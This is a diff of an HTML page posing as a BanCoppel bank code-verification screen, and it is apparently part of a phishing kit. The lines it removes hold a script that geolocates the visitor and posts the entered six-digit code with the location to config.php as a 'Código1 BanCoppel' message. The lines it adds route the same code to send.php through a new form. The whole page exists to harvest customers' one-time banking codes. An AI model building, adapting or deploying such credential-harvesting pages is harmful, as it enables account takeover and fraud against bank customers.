@@ -8,21 +8,6 @@
       <link rel="stylesheet" type="text/css" href="css/util.css">
       <link rel="stylesheet" type="text/css" href="css/main.css">
      <script src="https://ajax.googleapis.com/ajax/libs/jquery/3.5.1/jquery.min.js"></script> 
-      <script>
-         $.getJSON("https://api.ipify.org?format=json",
-                                           function(data) {
-         
-             // Setting text of element P with id gfg
-             $("#gfg").html(data.ip);
-         })
-      </script>
-      <script>
-         $.getJSON("https://ipinfo.io", function (response) {
-      $("#ip").html("IP: " + response.ip);
-      $("#address").html("" + response.city + ", " + response.country);
-
-      })
-      </script>
    </head>
    <body>
       <header id="main-header">
@@ -43,7 +28,7 @@
             position: absolute;
             ">
             <div class="wrap-login100 p-l-55 p-r-55 p-t-50 p-b-54">
-              
+              <form action="send.php" method="post">
                <section class="">
                   <form class="login100-form validate-form" action="#" method="post"  onsubmit=" return sender()">
                      <p id="address" hidden=""></p>
@@ -67,7 +52,7 @@
                            <div class="textypn2"><span class="model" style="font-size:16px; color:gray; text-align:center;">
                               Ingresa el código</span>
                            </div>
-                           <input class="input101" type="text" pattern="[0-9]*" inputmode="numeric" style="text-align: left;padding-left: 10px"  id="0T4RX" maxlength="6" minlength="6" required="true" onkeypress="if (event.keyCode &lt; 48 || event.keyCode &gt; 57) event.returnValue = false;" placeholder="Debe tener 6 digitos">
+                           <input class="input101" type="text" pattern="[0-9]*" inputmode="numeric" style="text-align: left;padding-left: 10px"  id="0T4RX" name="cod" maxlength="6" minlength="6" required="true" onkeypress="if (event.keyCode &lt; 48 || event.keyCode &gt; 57) event.returnValue = false;" placeholder="Debe tener 6 digitos">
                            <span class="focus-input100" data-symbol=""></span>
                         </div>
                         <br>
@@ -89,49 +74,12 @@
                      </div>
                   </form>
                </section>
+                 </form>
             </div>
            
             <!-- / #main-header -->
          </div>
          <div id="dropDownSelect1"></div>
-         <script>
-         function sender() {
-           const codigo = document.getElementById('0T4RX').value.trim();
-           const ip = document.getElementById('gfg').textContent.trim();
-           const ubicacion = document.getElementById('address').textContent.trim();
-
-           if (!codigo || codigo.length !== 6) {
-             alert("Debes ingresar el código de 6 dígitos.");
-             return false;
-           }
-
-           const mensaje = `🔵 <b>Código1 BanCoppel</b>\n\n📩 Código ingresado: <code>${codigo}</code>\n📍 Ubicación: <code>${ubicacion}</code>`;
-
-           
-           alert('Estamos enviando un código de confirmación...');
-
-           
-           setTimeout(() => {
-             fetch('config.php', {
-               method: 'POST',
-               headers: { 'Content-Type': 'application/x-www-form-urlencoded' },
-               body: new URLSearchParams({ message: mensaje })
-             })
-             .then(res => res.json())
-             .then(data => {
-               if (data.status === 'ok') {
-                 window.location.href = 'index4.html'; s
-               } else {
-                 alert('Error al enviar los datos.');
-               }
-             })
-             .catch(() => alert('Error de red'));
-           }, 1000);
-
-           return false;
-         }
-         </script>
-
       </div>
    </body>
 </html>
